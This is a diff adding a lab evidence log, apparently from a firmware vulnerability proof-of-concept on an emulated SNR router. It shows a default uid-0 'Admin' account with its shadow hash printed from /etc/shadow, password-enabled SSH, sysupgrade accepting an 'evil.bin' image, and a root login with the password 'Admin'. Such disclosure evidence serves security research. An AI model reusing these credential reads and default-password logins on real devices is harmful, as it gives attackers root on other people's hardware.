@@ -1,0 +1,39 @@
+[guest ttyAMA1] run 2026-12-29T01:51:31+0800 start
+### A. factory-default account state in the running system
+$ cat /etc/passwd | grep '^Admin'
+Admin:x:0:0:root:/root:/usr/bin/login_wrapper
+$ cat /etc/shadow | grep '^Admin'
+Admin:$1$K0mgkcxh$.JK3OpPEb0sL94JHUvAry1:0:0:99999:7:::
+$ grep -E 'PasswordAuth' /etc/config/dropbear
+	option PasswordAuth '1'
+	option RootPasswordAuth '1'
+$ ls -l /etc/rc.d/ | grep dropbear
+lrwxrwxrwx    1 Admin    root            18 Dec  2 17:01 K50dropbear -> ../init.d/dropbear
+lrwxrwxrwx    1 Admin    root            18 Dec  2 17:01 S19dropbear -> ../init.d/dropbear
+$ ps w | grep -E 'dropbear|nginx|uwsgi' | grep -v grep
+  585 Admin     4324 S    /usr/sbin/uwsgi --ini /etc/uwsgi/emperor.ini
+ 1140 Admin     2640 S    /usr/sbin/dropbear -F -P /var/run/dropbear.1.pid -p 22 -I 600 -K 300 -T 3
+$ netstat -lnt | grep -E ':(22|80|443) '
+tcp        0      0 0.0.0.0:22              0.0.0.0:*               LISTEN
+tcp        0      0 :::22                   :::*                    LISTEN
+[... banner "### B" and the md5sum/fwtool lines of the three test images omitted (see guest_ttyAMA1.log) ...]
+$ sysupgrade -T /lab/orig.bin
+rc=0
+$ sysupgrade -T /lab/evil.bin
+rc=0
+$ sysupgrade -T /lab/ctrl_otherboard.bin
+Device snr-ap622-i not supported by this image
+Supported devices: snr-cpe-ax2
+Image check 'fwtool_check_image' failed.
+rc=1
+$ sysupgrade -F -T /lab/ctrl_otherboard.bin
+Device snr-ap622-i not supported by this image
+Supported devices: snr-cpe-ax2
+Image check 'fwtool_check_image' failed but --force given - will update anyway!
+rc=0
+[host, same network namespace] poc/emu/evidence/ssh.txt  (command line wrapped here; SSH_ASKPASS supplies the password "Admin")
+$ ssh -F /dev/null -p 57881 -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o PubkeyAuthentication=no \
+      -o PreferredAuthentications=password,keyboard-interactive -o ConnectTimeout=15 -o LogLevel=ERROR Admin@127.0.0.1 \
+      'id; echo LOGIN_SHELL=$0; head -3 /etc/openwrt_release; grep ^Admin /etc/passwd'   (SSH_ASKPASS_REQUIRE=force)
+uid=0(Admin) gid=0(root)
+ssh_exit=0
